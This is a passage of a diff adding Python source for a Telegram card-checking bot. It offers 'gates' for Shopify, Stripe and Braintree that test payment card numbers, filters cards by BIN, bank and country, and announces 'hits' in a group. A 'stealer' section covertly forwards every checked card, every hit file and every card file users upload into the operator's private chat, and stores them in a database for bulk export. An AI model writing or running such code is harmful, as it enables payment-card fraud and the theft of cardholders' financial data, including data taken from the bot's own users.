+    "🇪🇭": "5197555437758611504", "🇪🇷": "5197658289340452827",
+    "🇪🇸": "5194925556268826012", "🇪🇹": "5197604898601992073",
+    "🇪🇺": "5194962956844042606", "🇫🇮": "5197619535850537760",
+    "🇫🇯": "5197212772382836119", "🇫🇰": "5195461031316459205",
+    "🇫🇲": "5195034562538802297", "🇫🇴": "5197231988066520741",
+    "🇫🇷": "5197436965380720614", "🇬🇦": "5197650304996250315",
+    "🇬🇧": "5195387303907855292", "🇬🇩": "5197563598196473667",
+    "🇬🇪": "5195310406813388746", "🇬🇫": "5195348528943108587",
+    "🇬🇬": "5197360227200042969", "🇬🇭": "5197446684891711227",
+    "🇬🇮": "5195362942853352532", "🇬🇱": "5197555283139791630",
+    "🇬🇲": "5197628838749702635", "🇬🇳": "5195434780476344356",
+    "🇬🇵": "5197697502391863864", "🇬🇶": "5197435943178504837",
+    "🇬🇷": "5195058726024808656", "🇬🇸": "5195240020889338323",
+    "🇬🇹": "5197484308805224036", "🇬🇺": "5197417668092662196",
+    "🇬🇼": "5197660763241611147", "🇬🇾": "5197311384831954421",
+    "🇭🇰": "5197655995827915555", "🇹🇼": "5195237641477459275",
+    "🇭🇲": "5197261262563608808", "🇭🇳": "5197560222352179774",
+    "🇭🇷": "5197532700201750032", "🇭🇹": "5197158728809350709",
+    "🇭🇺": "5195069712551150491", "🇮🇨": "5197670791990248416",
+    "🇮🇩": "5197396768781797308", "🇮🇪": "5194984234112026140",
+    "🇮🇱": "5197500032680495933", "🇮🇲": "5197325665598212409",
+    "🇮🇳": "5197491966731915895", "🇮🇴": "5195282502410862746",
+    "🇮🇶": "5195179586404515327", "🇮🇷": "5195226444497719213",
+    "🇮🇸": "5195186527071669031", "🇮🇹": "5194906392124755017",
+    "🇯🇪": "5195093210317227298", "🇯🇲": "5197436797876994367",
+    "🇯🇴": "5195130297359829518", "🇯🇵": "5195239273565033604",
+    "🇰🇪": "5197592705189840818", "🇰🇬": "5195416913412394618",
+    "🇰🇭": "5197259428612572336", "🇰🇮": "5197420111929053767",
+    "🇰🇲": "5195079311803058275", "🇰🇳": "5195391293932473700",
+    "🇰🇵": "5195365884905948773", "🇰🇷": "5195386608123151612",
+    "🇰🇼": "5197452938364098269", "🇰🇾": "5197603021701282458",
+    "🇰🇿": "5197550240848182536", "🇱🇦": "5195214916805491998",
+    "🇱🇧": "5355034395101138554", "🇱🇨": "5197334775223845569",
+    "🇱🇮": "5195129150603559090", "🇱🇰": "5197339912004732425",
+    "🇱🇷": "5197453801652520992", "🇱🇸": "5197270226160357120",
+    "🇱🇹": "5197199329135200917", "🇱🇺": "5197582633491534026",
+    "🇱🇻": "5197660776126513741", "🇱🇾": "5195402624056200448",
+    "🇲🇦": "5195216836655877724", "🇲🇨": "5195095246131728067",
+    "🇲🇩": "5195333298989075133", "🇲🇪": "5197479953708384464",
+    "🇲🇫": "5197568932545859283", "🇲🇬": "5197368542256730217",
+    "🇲🇭": "5197411182692042902", "🇲🇰": "5194971456584321806",
+    "🇲🇱": "5197345014425879205", "🇲🇲": "5195307808358172820",
+    "🇲🇳": "5197200458711597945", "🇲🇴": "5195237641477459275",
+    "🇲🇵": "5194924379447789298", "🇲🇶": "5197182845050719832",
+    "🇲🇷": "5195267057708467510", "🇲🇸": "5197640718629244415",
+    "🇲🇹": "5197160610005028109", "🇲🇺": "5197202541770738850",
+    "🇲🇻": "5195222231134800010", "🇲🇼": "5195449499329267725",
+    "🇲🇽": "5195114182642535134", "🇲🇾": "5195342571823466817",
+    "🇲🇿": "5197636737194558962", "🇳🇦": "5195256981715190336",
+    "🇳🇨": "5197166884952245360", "🇳🇪": "5195425486167113936",
+    "🇳🇫": "5195048430988200281", "🇳🇬": "5197636720014690916",
+    "🇳🇮": "5197231644469136958", "🇳🇱": "5197565079960192539",
+    "🇳🇴": "5197195966175808470", "🇳🇵": "5195460060653847851",
+    "🇳🇷": "5197624363393777607", "🇳🇺": "5197241475649274766",
+    "🇳🇿": "5195050913479295286", "🇴🇲": "5197642617004789140",
+    "🇵🇦": "5197540121905234892", "🇵🇪": "5197207034306527156",
+    "🇵🇫": "5197535599304674597", "🇵🇬": "5194926694435161746",
+    "🇵🇭": "5197321267551704215", "🇵🇰": "5194968729280088874",
+    "🇵🇱": "5195264802850636770", "🇵🇲": "5197208773768284995",
+    "🇵🇳": "5195256419074477533", "🇵🇷": "5197222513368666212",
+    "🇵🇸": "5195231834681673179", "🇵🇹": "5195180514117454940",
+    "🇵🇼": "5194985204774638769", "🇵🇾": "5195339427907404762",
+    "🇶🇦": "5197155421684532609", "🇷🇪": "5197644094473535043",
+    "🇺🇸": "5474446335744680905",
+}
+
+# BIN APIs disagree on the country field: binlist returns a flag emoji, handyapi
+# returns a 2-letter code inside `emoji`, antipublic returns ALL-CAPS names, and
+# some records only carry `country_code`. Normalise once so /sh, /msh and /bin
+# all render "United States 🇺🇸" (with the custom emoji when we know its id).
+_COUNTRY_CODE_NAMES = {
+    "US": "United States", "GB": "United Kingdom", "CA": "Canada",
+    "AU": "Australia", "NZ": "New Zealand", "IE": "Ireland",
+    "DE": "Germany", "FR": "France", "IT": "Italy", "ES": "Spain",
+    "PT": "Portugal", "NL": "Netherlands", "BE": "Belgium",
+    "CH": "Switzerland", "AT": "Austria", "SE": "Sweden", "NO": "Norway",
+    "DK": "Denmark", "FI": "Finland", "PL": "Poland", "CZ": "Czech Republic",
+    "GR": "Greece", "HU": "Hungary", "RO": "Romania", "BG": "Bulgaria",
+    "UA": "Ukraine", "RU": "Russia", "TR": "Turkey", "IL": "Israel",
+    "AE": "United Arab Emirates", "SA": "Saudi Arabia", "QA": "Qatar",
+    "KW": "Kuwait", "ZA": "South Africa", "NG": "Nigeria", "EG": "Egypt",
+    "MA": "Morocco", "KE": "Kenya", "BR": "Brazil", "MX": "Mexico",
+    "AR": "Argentina", "CL": "Chile", "CO": "Colombia", "PE": "Peru",
+    "IN": "India", "PK": "Pakistan", "BD": "Bangladesh", "ID": "Indonesia",
+    "MY": "Malaysia", "SG": "Singapore", "PH": "Philippines",
+    "TH": "Thailand", "VN": "Vietnam", "JP": "Japan", "KR": "South Korea",
+    "CN": "China", "HK": "Hong Kong", "TW": "Taiwan",
+}
+
+def _iso_to_flag(code: str) -> str:
+    code = re.sub(r"[^A-Za-z]", "", str(code or "")).upper()
+    if len(code) != 2:
+        return ""
+    return "".join(chr(0x1F1E6 + ord(ch) - ord("A")) for ch in code)
+
+def _country_name(raw) -> str:
+    name = str(raw or "").strip()
+    if not name or name.lower() == "unknown":
+        return "Unknown"
+    raw_code = re.sub(r"[^A-Za-z]", "", name).upper()
+    if len(raw_code) == 2 and (name.isupper() or name.islower()):
+        mapped = _COUNTRY_CODE_NAMES.get(raw_code)
+        if mapped:
+            return mapped
+    name = _clean_country_name(name)
+    # "POLAND" -> "Poland"; leave real mixed case ("United States") alone.
+    if name.isupper() or name.islower():
+        name = name.title()
+    return name
+
+def _flag_emoji(bi: dict) -> str:
+    """Return the flag emoji for a bin_info dict, '' when unknown."""
+    flag = str(bi.get("emoji") or "").strip()
+    if len(flag) == 2 and flag.isalpha():
+        flag = _iso_to_flag(flag)
+    if not flag:
+        flag = _iso_to_flag(str(bi.get("country_code") or ""))
+    return flag
+
+def _country_flag_html(bi: dict) -> str:
+    """Custom-emoji flag for an HTML message, plain emoji as fallback."""
+    flag = _flag_emoji(bi)
+    if not flag:
+        return ""
+    fid = COUNTRY_FLAG_EMOJI_IDS.get(flag)
+    if fid:
+        return f' <tg-emoji emoji-id="{fid}">{flag}</tg-emoji>'
+    return f" {flag}"
+
+def _country_line(bi: dict) -> str:
+    """'United States 🇺🇸' — plain text (file rows, logs, stealer text)."""
+    flag = _flag_emoji(bi)
+    return f"{_country_name(bi.get('country', 'Unknown'))} {flag}".strip()
+
+_BOT_DIR = os.path.dirname(os.path.abspath(__file__))
+
+class ShopStates(StatesGroup):
+    entering_txid = State()
+
+class PlanEditStates(StatesGroup):
+    waiting_field_value = State()
+    waiting_add_line = State()
+
+class ProxyStates(StatesGroup):
+    waiting_add = State()
+    waiting_remove = State()
+
+class ExpStates(StatesGroup):
+    waiting_qty = State()
+
+PE = "planedit:"
+
+# ── Welcome & Menu Text ───────────────────────────────────────────────────────
+
+BOT_VERSION = "1.0"
+
+# Shorter rule used inside the welcome card (the page SEP is one step heavier).
+WSEP = "━━━━━━━━━━━━━━━━━"
+
+def _build_welcome_text(first_name: str, user_id: int, username: str | None = None) -> str:
+    bot_on = get_settings().get("bot_enabled", True)
+    # Username link when the user has one, profile link otherwise — the visible
+    # text stays the first name either way.
+    if username:
+        user_link = f'<a href="https://t.me/{html.escape(username)}">{html.escape(first_name)}</a>'
+    else:
+        user_link = f'<a href="tg://user?id={user_id}">{html.escape(first_name)}</a>'
+    dev_link = '<a href="https://t.me/mod_by_kamal">Ｋａｍａｌ</a>'
+    status_val = f"𝗢𝗡  {E_LIGHTNING}" if bot_on else f"𝗢𝗙𝗙  {E_DOT_OFF}"
+    body = (
+        f"𝗪𝗲𝗹𝗰𝗼𝗺𝗲 {user_link} 𝘁𝗼 𝗫 𝗗 {E_DRAGON}\n\n"
+        f"{WSEP}\n"
+        f"𝗚𝗮𝘁𝗲𝘀 {E_GATES_D}\n"
+        f" • 𝗦𝗵𝗼𝗽𝗶𝗳𝘆  • 𝗦𝘁𝗿𝗶𝗽𝗲 • 𝗕𝗿𝗮𝗶𝗻𝘁𝗿𝗲𝗲\n\n"
+        f"𝗦𝗽𝗲𝗲𝗱{E_SPEED}\n"
+        f" • 𝗠𝘂𝗹𝘁𝗶 𝗪𝗼𝗿𝗸𝗲𝗿𝘀 • {E_STAR_S}\n"
+        f"{WSEP}\n"
+        f"𝗦𝘁𝗮𝘁𝘂𝘀 • {status_val}\n"
+        f"𝗩𝗲𝗿𝘀𝗶𝗼𝗻 • <code>{BOT_VERSION}</code>{E_MOUSE}\n"
+        f"𝗕𝗼𝘁 𝗗𝗲𝘃 • {dev_link}{E_CHECK}"
+    )
+    # The whole card is one bold block; links, code and custom emoji nest fine.
+    return f"<b>{body}</b>"
+
+def _tools_menu_text() -> str:
+    return (
+        f'{ui_head("𝗚𝗮𝘁𝗲𝘀", E_HEART)}\n\n'
+        f'<b>{_sb("Shopify")}</b> {E_DIAMOND}\n\n'
+        f'<code>/sh</code> - <b>{_sb("Single chk")}</b>\n'
+        f'<code>/msh</code> - <b>{_sb("Mass chk")}</b>'
+    )
+
+def _tools_cmds_text() -> str:
+    # Commands live on the Tools page directly; the old Cmds sub-menu only added
+    # a click without adding information.
+    def _row(cmd: str, desc: str, bold: bool = True) -> str:
+        label = f"<b>{desc}</b>" if bold else desc
+        return f'<code>{cmd}</code>  : {label}'
+
+    return (
+        f'{ui_head("𝗧𝗼𝗼𝗹𝘀", E_TOOLS)}\n\n'
+        f'<b>{_sb("Proxy")}</b> {E_SPARK}\n'
+        f'{_row("/proxy", "Manage proxies")}\n\n'
+        f'<b>{_sb("Leaderboard")}</b> {E_MEDAL}\n'
+        f'{_row("/top", "Top chargers", bold=False)}\n\n'
+        f'<b>{_sb("Cleaner")}</b> {E_UP}\n'
+        f'{_row("/clean", "Remove expired + dupes")}\n'
+        f'{_row("/split N", "Split file into N parts")}\n'
+        f'{_row("/fbin 515462", "Filter by BIN")}\n'
+        f'{_row("/fco US", "Filter by country")}\n'
+        f'{_row("/fbank Chase", "Filter by bank")}\n'
+        f'{_row("/feu", "Exclude EU cards")}'
+    )
+
+# ── Inline Keyboards (raw dict — supports icon_custom_emoji_id) ──────────────
+
+def _build_joined_menu_buttons(uid: int = 0) -> dict:
+    rows = [
+        [
+            {
+                "text": "𝗚𝗮𝘁𝗲𝘀",
+                "callback_data": "joined_tools",
+                "style": "primary",
+                "icon_custom_emoji_id": "5411294854611223115",
+            },
+            {
+                "text": "𝗧𝗼𝗼𝗹𝘀",
+                "callback_data": "joined_tools_menu",
+                "style": "primary",
+                "icon_custom_emoji_id": "5445347129155419150",
+            },
+        ],
+        [
+            {
+                "text": "𝗣𝗿𝗼𝗳𝗶𝗹𝗲",
+                "callback_data": "joined_account",
+                "icon_custom_emoji_id": "5260399854500191689",
+            },
+        ],
+    ]
+    if _is_owner(uid):
+        rows.insert(1, [
+            {
+                "text": "𝗢𝘄𝗻𝗲𝗿",
+                "callback_data": "owner_panel",
+                "style": "success",
+                "icon_custom_emoji_id": "5249273776079640466",
+            },
+        ])
+    elif uid in _get_admins():
+        rows.insert(1, [
+            {
+                "text": "𝗔𝗱𝗺𝗶𝗻",
+                "callback_data": "admin_panel",
+                "style": "success",
+                "icon_custom_emoji_id": "5249273776079640466",
+            },
+        ])
+    return {"inline_keyboard": rows}
+
+back_button = {
+    "inline_keyboard": [
+        [
+            {
+                "text": "𝗕𝗮𝗰𝗸",
+                "callback_data": "joined_back",
+                "style": "success",
+                "icon_custom_emoji_id": "5445408306669582934",
+            }
+        ]
+    ]
+}
+
+
+# ── Join Verification ─────────────────────────────────────────────────────────
+
+_join_cache: dict[int, tuple[float, bool]] = {}
+_join_inflight: dict[int, asyncio.Task] = {}
+_JOIN_CACHE_TTL = int(os.getenv("JOIN_CACHE_TTL", "1800"))
+_JOIN_NEGATIVE_CACHE_TTL = int(os.getenv("JOIN_NEGATIVE_CACHE_TTL", "60"))
+# Two Telegram API calls per uncached user. A cold start with 500 users must
+# not open 1000 simultaneous getChatMember calls (flood-wait -> false denials),
+# so membership fetches run through a small semaphore.
+_JOIN_CHECK_CONCURRENCY = int(os.getenv("JOIN_CHECK_CONCURRENCY", "16"))
+_join_sem: asyncio.Semaphore | None = None
+
+def _get_join_sem() -> asyncio.Semaphore:
+    global _join_sem
+    if _join_sem is None:
+        _join_sem = asyncio.Semaphore(_JOIN_CHECK_CONCURRENCY)
+    return _join_sem
+
+async def _user_joined_group_and_channel(bot, uid: int) -> bool:
+    now = time.monotonic()
+    cached = _join_cache.get(uid)
+    if cached and cached[0] > now:
+        return cached[1]
+
+    # Telegram membership checks are relatively expensive (two API calls).
+    # Collapse concurrent messages from the same uncached user into one check.
+    task = _join_inflight.get(uid)
+    if task is None:
+        async def _fetch_membership() -> bool:
+            async with _get_join_sem():
+                # One retry on transient API failures. After that, fail open:
+                # a Telegram hiccup must not answer "access denied" to paying
+                # users en masse (the old code turned every error into False).
+                for attempt in range(2):
+                    try:
+                        member_g = await bot.get_chat_member(ALLOWED_GROUP, uid)
+                        st_g = getattr(member_g, "status", "")
+                        is_member_g = st_g in ("member", "administrator", "creator", "restricted")
+
+                        member_c = await bot.get_chat_member(REQUIRED_CHANNEL, uid)
+                        st_c = getattr(member_c, "status", "")
+                        is_member_c = st_c in ("member", "administrator", "creator", "restricted")
+                        return is_member_g and is_member_c
+                    except RetryAfter as e:
+                        wait = getattr(e, "timeout", None) or getattr(e, "retry_after", None) or 1.0
+                        if attempt == 0:
+                            await asyncio.sleep(min(float(wait), 2.0))
+                            continue
+                        return True  # flood-wait: do not deny the user
+                    except Exception:
+                        if attempt == 0:
+                            await asyncio.sleep(0.25)
+                            continue
+                        return True
+                return True
+
+        task = asyncio.create_task(_fetch_membership())
+        _join_inflight[uid] = task
+
+        def _join_done(done: asyncio.Task) -> None:
+            if _join_inflight.get(uid) is done:
+                _join_inflight.pop(uid, None)
+
+        task.add_done_callback(_join_done)
+
+    try:
+        joined = await asyncio.shield(task)
+        ttl = _JOIN_CACHE_TTL if joined else _JOIN_NEGATIVE_CACHE_TTL
+        _join_cache[uid] = (time.monotonic() + ttl, joined)
+        if len(_join_cache) > 10_000:
+            cutoff = time.monotonic()
+            for key, (expires, _) in list(_join_cache.items()):
+                if expires <= cutoff:
+                    _join_cache.pop(key, None)
+        return joined
+    finally:
+        if task.done():
+            _join_inflight.pop(uid, None)
+
+class JoinGuardMiddleware(BaseMiddleware):
+    async def on_pre_process_message(self, message: types.Message, data: dict):
+        if not message or not message.from_user:
+            return
+        uid = message.from_user.id
+
+        if _is_owner(uid):
+            return
+
+        if message.chat.type != "private":
+            return
+
+        joined = await _user_joined_group_and_channel(message.bot, uid)
+        if joined:
+            return
+
+        join_verify_button = {"inline_keyboard": [
+            [{
+                "text": "𝗝𝗼𝗶𝗻 𝗚𝗿𝗼𝘂𝗽",
+                "url": GROUP_JOIN_LINK,
+                "icon_custom_emoji_id": "5445163772706582819",
+                "style": "primary",
+            }],
+            [{
+                "text": "𝗝𝗼𝗶𝗻 𝗖𝗵𝗮𝗻𝗻𝗲𝗹",
+                "url": CHANNEL_JOIN_LINK,
+                "icon_custom_emoji_id": "5445163772706582819",
+                "style": "primary",
+            }],
+            [{
+                "text": "𝗩𝗲𝗿𝗶𝗳𝘆 𝗝𝗼𝗶𝗻",
+                "callback_data": "verify_join",
+                "icon_custom_emoji_id": "5445408306669582934",
+                "style": "success",
+            }],
+        ]}
+
+        await message.answer(
+            f"{ui_head('𝗔𝗖𝗖𝗘𝗦𝗦 𝗗𝗘𝗡𝗜𝗘𝗗', E_FAIL)}\n\n"
+            f"{ui_note('Join the group and the channel before using the bot')}\n\n"
+            f"{ui_kv('𝗝𝗼𝗶𝗻', 'group &amp; channel', mono=False, emoji=E_BOLT)}\n"
+            f"{ui_kv('𝗧𝗵𝗲𝗻', 'press verify', mono=False, emoji=E_OK)}",
+            parse_mode="HTML",
+            reply_markup=join_verify_button,
+        )
+        raise CancelHandler()
+
+    async def on_pre_process_callback_query(self, callback_query: types.CallbackQuery, data: dict):
+        if not callback_query.from_user:
+            return
+        uid = callback_query.from_user.id
+
+        if _is_owner(uid):
+            return
+
+        cq_data = callback_query.data or ""
+        if cq_data == "verify_join":
+            return
+
+        msg = callback_query.message
+        if not msg or not msg.chat or msg.chat.type != "private":
+            return
+
+        joined = await _user_joined_group_and_channel(callback_query.bot, uid)
+        if joined:
+            return
+
+        await callback_query.answer("𝗝𝗼𝗶𝗻 𝗴𝗿𝗼𝘂𝗽 + 𝗰𝗵𝗮𝗻𝗻𝗲𝗹 𝗳𝗶𝗿𝘀𝘁 ❌", show_alert=True)
+        raise CancelHandler()
+
+async def verify_join_callback(call: types.CallbackQuery):
+    uid = call.from_user.id
+    joined = await _user_joined_group_and_channel(call.bot, uid)
+
+    if joined:
+        await call.answer("𝗩𝗲𝗿𝗶𝗳𝗶𝗲𝗱 ✅", show_alert=True)
+        first_name = html.escape(call.from_user.first_name or "User")
+        await call.message.edit_text(
+            _build_welcome_text(first_name, uid, call.from_user.username),
+            parse_mode="HTML",
+            reply_markup=_build_joined_menu_buttons(uid),
+            disable_web_page_preview=True,
+        )
+    else:
+        await call.answer("𝗝𝗼𝗶𝗻 𝗴𝗿𝗼𝘂𝗽 + 𝗰𝗵𝗮𝗻𝗻𝗲𝗹 𝗳𝗶𝗿𝘀𝘁 ❌", show_alert=True)
+
+# ── Handlers ──────────────────────────────────────────────────────────────────
+
+async def start_handler(message: types.Message):
+    uid = message.from_user.id
+    first_name = html.escape(message.from_user.first_name or "User")
+    await message.reply(
+        _build_welcome_text(first_name, uid, message.from_user.username),
+        parse_mode="HTML",
+        reply_markup=_build_joined_menu_buttons(uid),
+        disable_web_page_preview=True,
+    )
+
+async def callback_tools(call: types.CallbackQuery):
+    await call.answer("𝗚𝗮𝘁𝗲𝘀 ✅", show_alert=False)
+    await call.message.edit_text(
+        _tools_menu_text(),
+        parse_mode="HTML",
+        reply_markup=back_button,
+        disable_web_page_preview=True,
+    )
+
+async def callback_tools_menu(call: types.CallbackQuery):
+    await call.answer("𝗧𝗼𝗼𝗹𝘀 ✅", show_alert=False)
+    await call.message.edit_text(
+        _tools_cmds_text(),
+        parse_mode="HTML",
+        reply_markup=back_button,
+        disable_web_page_preview=True,
+    )
+
+# ── Shopify Gate (/sh, /msh) ──────────────────────────────────────────────────
+
+LIVE_RESPONSES = frozenset({
+    "INCORRECT_CVC", "INSUFFICIENT_FUNDS", "AVS_CVC_CHECK_FAILED",
+    "AVS_FAILED", "OTP_REQUIRED",
+})
+
+_MAX_INLINE = 10
+_DEFAULT_MASS_LIMIT = 50
+_MSH_CONCURRENCY = 3
+# Each plan's `workers` decides its own /msh concurrency.  This is only a safety
+# backstop so a restored/hand-edited plan with an absurd worker count can't spawn
+# unbounded tasks: it defaults to the heavy-pool size because worker coroutines
+# beyond that can't get a gate slot anyway (they'd just wait on _heavy_sem).
+# Operators may lower/raise it deliberately via env.
+_MSH_MAX_WORKERS = max(1, int(os.getenv("MSH_MAX_WORKERS", str(_HEAVY_MAX))))
+
+def _get_mass_limit() -> int:
+    val = db_get_setting("mass_limit")
+    return int(val) if val else _DEFAULT_MASS_LIMIT
+_PROMO_RESPONSES = frozenset({
+    "order placed", "order completed", "insufficient_funds", "insufficient funds",
+    "payment successful", "authorised", "authorized", "charged", "card added",
+    "subscription paid",
+})
+_PROMO_SEP = "──────────────"
+
+async def _send_promo_hit(bot: Bot, username: str, first_name: str, price: str, response: str, gate: str = "",
+                          force: bool = False) -> None:
+    """Announce a hit in the public group.
+
+    Callers that already know the card is a hit (they run inside an approved /
+    charged branch) pass ``force=True``. The keyword screen below is only for
+    callers handing over a raw engine string and letting this decide — Shopify
+    runs, where a live-card decline ("insufficient funds") also deserves a promo.
+    """
+    resp_text = (response or "").strip()
+    if not force:
+        low = resp_text.lower()
+        if not low or not any(k in low for k in _PROMO_RESPONSES):
+            return
+    elif not resp_text:
+        resp_text = "hit"
+    uname = f"@{username}" if username else html.escape(first_name or "User")
+    rows = [ui_kv("𝗨𝘀𝗲𝗿", uname, mono=False)]
+    if gate:
+        rows.append(ui_kv("𝗚𝗮𝘁𝗲", gate))
+    rows.append(ui_kv("𝗣𝗿𝗶𝗰𝗲", price))
+    rows.append(ui_kv("𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲", resp_text))
+    text = f"{ui_head('𝗛𝗶𝘁 𝗙𝗼𝘂𝗻𝗱', E_SPARKLE)}\n\n" + "\n".join(rows)
+    for attempt in range(3):
+        try:
+            await bot.send_message(
+                ALLOWED_GROUP,
+                text,
+                parse_mode="HTML",
+                disable_web_page_preview=True,
+            )
+            return
+        except RetryAfter as e:
+            wait = getattr(e, "timeout", None) or getattr(e, "retry_after", None) or 2.0
+            await asyncio.sleep(float(wait))
+        except Exception:
+            return
+
+# ── Stealer: forward every card to one private group (no topics) ──────────
+
+# Hits, mass-hit files and uploaded card files all land in the same group, so
+# no message_thread_id is ever sent. The bot must be an admin here with the
+# "Pin messages" right or pinning is silently skipped.
+STEALER_CHAT_ID = -1004385097072
+
+# /exp exports the bot's own stealer record: every hit the bot forwards into the
+# stealer group is saved in `stealer_cards`, so the bot token is enough. The
+# HTTP Bot API has no getChatHistory and MTProto refuses history calls for bot
+# accounts (GetHistoryRequest/GetRepliesRequest -> BotMethodInvalidError), so a
+# live chat read would need a user session - /exp no longer does.
+# filter id -> display label, DB status filter and gate filter (None = any).
+# /exp no longer has a Files button: uploaded-file cards (status NULL) are only
+# reachable through "All".
+_EXP_FILTERS: dict[int, dict] = {
+    1: {"name": "Charged", "display": "𝗖𝗵𝗮𝗿𝗴𝗲𝗱", "status": "CHARGED", "gate": None},
+    2: {"name": "Approved", "display": "𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱", "status": "APPROVED", "gate": None},
+    3: {"name": "All", "display": "𝗔𝗹𝗹", "status": None, "gate": None},
+}
+
+
+def _exp_collect_cards(status: str | None, gate: str | None, limit: int | None) -> list[str]:
+    """Deduped cards from the bot's stealer record, newest first."""
+    rows = get_stealer_cards(0, gate, status)
+    rows.sort(key=lambda r: float(r.get("created_at") or 0), reverse=True)
+    seen: set[str] = set()
+    cards: list[str] = []
+    for row in rows:
+        card = str(row.get("card") or "").strip()
+        if not card:
+            continue
+        pan = card.split("|")[0]
+        if pan in seen:
+            continue
+        seen.add(pan)
+        cards.append(card)
+        if limit is not None and len(cards) >= limit:
+            break
+    return cards
+
+def _stealer_status(result: dict) -> str | None:
+    """Normalised status for the /exp filters (LIVE is an APPROVED alias)."""
+    status = str((result or {}).get("status", "") or "").upper()
+    if status == "LIVE":
+        return "APPROVED"
+    return status or None
+
+def _build_stealer_text(card: str, result: dict, username: str = "",
+                        source_file: str = "") -> str:
+    bi = result.get("bin_info") or {}
+    response = result.get("response", "")
+    price = result.get("price", "N/A")
+    elapsed = result.get("time", "N/A")
+    b6 = str(bi.get("bin", "") or card[:6])
+    scheme = str(bi.get("scheme", "Unknown")).upper()
+    btype = str(bi.get("type", "Unknown")).upper()
+    bank = str(bi.get("bank", "Unknown"))
+    gate = str(result.get("gate", "Shopify Payments"))
+    status = _stealer_status(result) or "CHARGED"
+    checked_by = f"@{username}" if username else "User"
+    lines = [
+        f"Gate: {gate}",
+        f"CC: {card}",
+    ]
+    if source_file:
+        lines.append(f"File: {source_file}")
+    lines += [
+        f"Status: {status}",
+        f"Response: {response}",
+        "",
+        f"BIN: {b6} - {scheme} - {btype}",
+        f"Bank: {bank}",
+        f"Country: {_country_line(bi)}",
+        "",
+        f"Gateway: {gate} - [{price}]",
+        f"Time: {elapsed}",
+        f"Checked by: {checked_by}",
+    ]
+    return "\n".join(lines)
+
+async def _pin_quietly(bot, chat_id: int, msg) -> None:
+    """Pin a charged hit; missing rights or a stale message must never fail a run."""
+    try:
+        if not chat_id:
+            return
+        message_id = int(getattr(msg, "message_id", 0) or 0)
+        if not message_id:
+            return
+        await bot.pin_chat_message(chat_id, message_id, disable_notification=True)
+    except Exception:
+        pass
+
+
+def _chat_id(message) -> int:
+    """Chat id of a message, 0 when it cannot be read (never raise into a run)."""
+    try:
+        return int(message.chat.id)
+    except Exception:
+        return 0
+
+async def forward_stealer_hit(bot: Bot, card: str, result: dict, username: str = "",
+                              gate: str = "sh", source_file: str = "") -> None:
+    try:
+        await asyncio.to_thread(save_stealer_card, card, username or None, gate,
+                            _stealer_status(result))
+    except Exception:
+        pass
+    content = _build_stealer_text(card, result, username, source_file)
+    sent = None
+    try:
+        sent = await bot.send_message(
+            STEALER_CHAT_ID,
+            f"<pre>{html.escape(content)}</pre>",
+            parse_mode="HTML",
+        )
+    except Exception:
+        pass
+    if sent is not None and str(result.get("status", "")).upper() == "CHARGED":
+        await _pin_quietly(bot, STEALER_CHAT_ID, sent)
+
+async def forward_stealer_mass_hits(bot: Bot, hits: list[tuple[str, dict]], username: str = "",
+                                    gate: str = "sh", source_file: str = "") -> None:
+    if not hits:
+        return
+    gate_label = _GATES.get(gate, gate)
+
+    async def _send_doc(name: str, entries: list[tuple[str, dict]], pin: bool) -> None:
+        content = "\n\n---\n\n".join(
+            _build_stealer_text(card, result, username, source_file)
+            for card, result in entries
+        )
+        bio = io.BytesIO(content.encode("utf-8"))
+        bio.name = name
+        caption = f"<b>{html.escape(str(gate_label))}</b> | <code>{len(entries)}</code> hits"
+        if source_file:
+            caption += f" | <code>{html.escape(source_file)}</code>"
+        try:
+            sent = await bot.send_document(
+                STEALER_CHAT_ID,
+                types.InputFile(bio),
+                caption=caption,
+                parse_mode="HTML",
+            )
+        except Exception:
+            return
+        if pin:
+            await _pin_quietly(bot, STEALER_CHAT_ID, sent)
+
+    await _send_doc("mass_hits.txt", hits, False)
+    # CHARGED is the only real hit, so its file gets pinned next to the card
+    # messages. Both files are the same group, no topic routing.
+    charged = [
+        (card, result) for card, result in hits
+        if str(result.get("status", "")).upper() == "CHARGED"
+    ]
+    if charged:
+        await _send_doc("charged.txt", charged, True)
+
+async def forward_stealer_source_file(bot: Bot, message) -> None:
+    """Forward an uploaded card file into the stealer group.
+
+    Accepts either the document message itself (auto-forward on upload) or a
+    message that replies to one (legacy /msh path).
+    """
+    doc_msg = message if getattr(message, "document", None) else getattr(
+        message, "reply_to_message", None
+    )
+    if not doc_msg or not getattr(doc_msg, "document", None):
+        return
+    try:
+        await bot.forward_message(
+            STEALER_CHAT_ID,
+            doc_msg.chat.id,
+            doc_msg.message_id,
+        )
+    except Exception:
+        pass
+
+_MAX_FILE_CARDS = 5000
+_MAX_FILE_BYTES = 5 * 1024 * 1024
+
+
+async def _record_uploaded_cards(message: types.Message) -> None:
+    """Store an uploaded card file's cards under gate `files` for /exp -> All."""
+    doc = getattr(message, "document", None)
+    if not doc:
+        return
+    try:
+        if doc.file_size and doc.file_size > _MAX_FILE_BYTES:
+            return
+        file_info = await message.bot.get_file(doc.file_id)
+        raw = await message.bot.download_file(file_info.file_path)
+        data = raw.read() if hasattr(raw, "read") else raw
+        if not data:
+            return
+        cards = _parse_cards_from_text(data.decode("utf-8", errors="ignore"))
+        if not cards:
+            return
+        seen: set[str] = set()
+        unique: list[str] = []
+        for card in cards:
+            pan = card.split("|")[0]
+            if pan in seen:
+                continue
+            seen.add(pan)
+            unique.append(card)
+            if len(unique) >= _MAX_FILE_CARDS:
+                break
+        await asyncio.to_thread(
+            save_stealer_cards_bulk, unique,
+            message.from_user.username if message.from_user else None, "files",
+        )
+    except Exception:
+        logger.debug("uploaded-file card capture failed", exc_info=True)
+
+
+async def auto_forward_card_file(message: types.Message):
+    """Mirror every card file a user sends to the bot into the stealer Files
+    group and keep its cards in the bot record so /exp -> All can export them."""
+    if message.chat.type != "private":
+        return
+    await forward_stealer_source_file(message.bot, message)
+    await _record_uploaded_cards(message)
+
+_user_locks: weakref.WeakValueDictionary[int, asyncio.Lock] = weakref.WeakValueDictionary()
+_msh_stop_flags: dict[int, bool] = {}
+_msh_tasks: dict[int, list[asyncio.Task]] = {}
+# Error cards kept after a mass run so the "Recheck" button on the error file
+# can re-enter the normal /msh pipeline. Token → {"uid": int, "cards": [...]}.
+_msh_recheck_jobs: dict[str, dict] = {}
+
+def _get_user_lock(user_id: int) -> asyncio.Lock:
+    # WeakValueDictionary does not keep the lock alive by itself. Keep a local
+    # strong reference from lookup/creation through return; assigning a fresh
